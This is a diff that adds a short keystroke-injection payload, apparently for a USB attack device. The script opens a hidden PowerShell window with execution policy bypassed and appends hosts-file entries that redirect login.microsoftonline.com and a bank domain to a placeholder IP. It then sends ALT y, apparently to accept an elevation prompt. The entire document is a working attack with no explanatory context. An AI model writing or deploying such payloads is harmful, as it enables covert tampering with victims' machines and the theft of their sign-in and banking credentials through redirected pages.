@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Content C:\Windows\System32\drivers\etc\hosts
+STRING  ('`n#IP#  login.microsoftonline.com`n#IP#  www.bank.com')"
+ENTER
+DELAY 2500
+ALT y
